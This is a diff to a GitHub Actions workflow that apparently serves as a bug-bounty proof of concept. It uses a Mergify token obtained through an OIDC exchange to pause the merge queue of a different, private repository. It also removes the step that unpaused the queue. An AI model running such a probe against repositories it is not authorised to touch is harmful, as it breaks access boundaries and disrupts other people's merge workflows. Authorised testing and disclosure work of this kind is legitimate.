@@ -1,4 +1,4 @@
-name: Mergify OIDC pinned action
+name: Mergify OIDC mismatched ref probe
 
 on:
   workflow_call:
@@ -14,7 +14,7 @@ jobs:
       contents: read
       id-token: write
     steps:
-      - name: Exchange token and pause own queue
+      - name: Exchange token and test private sibling boundary
         shell: bash
         run: |
           set -euo pipefail
@@ -36,31 +36,19 @@ jobs:
           printf 'exchange_status=%s\n' "$exchange_status"
           if [ "$exchange_status" != 200 ]; then
             printf '%s\n' "$exchange_body" | jq -c '{error_code,detail}'
-            exit 1
+            exit 0
           fi
           token="$(printf '%s\n' "$exchange_body" | jq -r .token)"
           echo "::add-mask::$token"
 
           pause="$({
-            jq -n --arg reason 'L-0093 positive control' '{reason:$reason}' \
+            jq -n --arg reason 'L-0093 mismatched reusable ref probe' '{reason:$reason}' \
               | curl -sS -X PUT -H "Authorization: Bearer $token" \
                   -H 'Content-Type: application/json' --data @- \
-                  -w '\n%{http_code}' "$api/repos/$GITHUB_REPOSITORY/merge-queue/pause"
+                  -w '\n%{http_code}' \
+                  "$api/repos/h1-poc-ghcr-xfer-027fc0/mfy-bp-7q2/merge-queue/pause"
           })"
           pause_status="$(printf '%s\n' "$pause" | tail -n1)"
           pause_body="$(printf '%s\n' "$pause" | sed '$d')"
-          printf 'pause_status=%s\n' "$pause_status"
+          printf 'private_pause_status=%s\n' "$pause_status"
           printf '%s\n' "$pause_body" | jq -c .
-          if [ "$pause_status" -lt 200 ] || [ "$pause_status" -ge 300 ]; then
-            exit 1
-          fi
-
-          restore="$({
-            curl -sS -X DELETE -H "Authorization: Bearer $token" \
-              -w '\n%{http_code}' "$api/repos/$GITHUB_REPOSITORY/merge-queue/pause"
-          })"
-          restore_status="$(printf '%s\n' "$restore" | tail -n1)"
-          restore_body="$(printf '%s\n' "$restore" | sed '$d')"
-          printf 'restore_status=%s\n' "$restore_status"
-          printf '%s\n' "$restore_body" | jq -c .
-          test "$restore_status" -ge 200 -a "$restore_status" -lt 300
